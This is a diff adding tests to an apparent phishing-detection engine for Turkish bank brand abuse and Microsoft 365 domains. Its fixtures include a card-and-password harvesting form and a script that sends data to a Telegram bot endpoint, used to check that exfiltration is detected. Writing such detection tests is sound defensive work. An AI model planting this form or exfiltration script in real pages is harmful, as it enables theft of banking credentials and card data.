@@ -199,3 +199,26 @@ def test_a_brand_on_its_own_domain_is_never_brand_abuse_even_without_the_trusted
         assert not codes & {'brand_in_host', 'brand_in_path', 'lookalike', 'lure_words'}, (url, codes)
     codes = {s.code for s in url_signals(parse('https://garanti-giris.top/login'), trust=False)}
     assert 'brand_in_host' in codes and 'lure_words' in codes
+
+
+def test_a_brand_own_login_or_card_page_is_not_judged_on_its_form():
+    from modules.engine import score as eng
+    from modules.engine.page_signals import Page
+    html = ('<title>İşCep Giriş</title><form><input name="kart_no"><input name="cvv">'
+            '<input type="password" name="sifre"></form>' + '<p>x</p>' * 50)
+    _, own, _, _ = eng.collect_url('https://www.isbank.com.tr/', fetch=lambda u: Page(u, 200, html), rdap=lambda r: None,
+                                   trust=False)
+    assert not {'card_form', 'password_form', 'brand_login_offsite'} & {s.code for s in own}
+    _, kit, _, _ = eng.collect_url('https://isbank-giris.top/', fetch=lambda u: Page(u, 200, html), rdap=lambda r: None)
+    assert {'card_form', 'brand_in_host'} <= {s.code for s in kit}
+    # Exfiltration still counts on the brand's own domain (a compromised page).
+    tg = html + '<script>fetch("https://api.telegram.org/bot123:abc/sendMessage")</script>'
+    _, hacked, _, _ = eng.collect_url('https://www.isbank.com.tr/', fetch=lambda u: Page(u, 200, tg), rdap=lambda r: None,
+                                      trust=False)
+    assert 'telegram_exfil' in {s.code for s in hacked}
+
+
+def test_microsoft_365_new_domain_is_microsoft():
+    from modules.engine.signals import parse
+    from modules.engine.url_signals import brand_owned
+    assert brand_owned(parse('https://m365.cloud.microsoft/'))
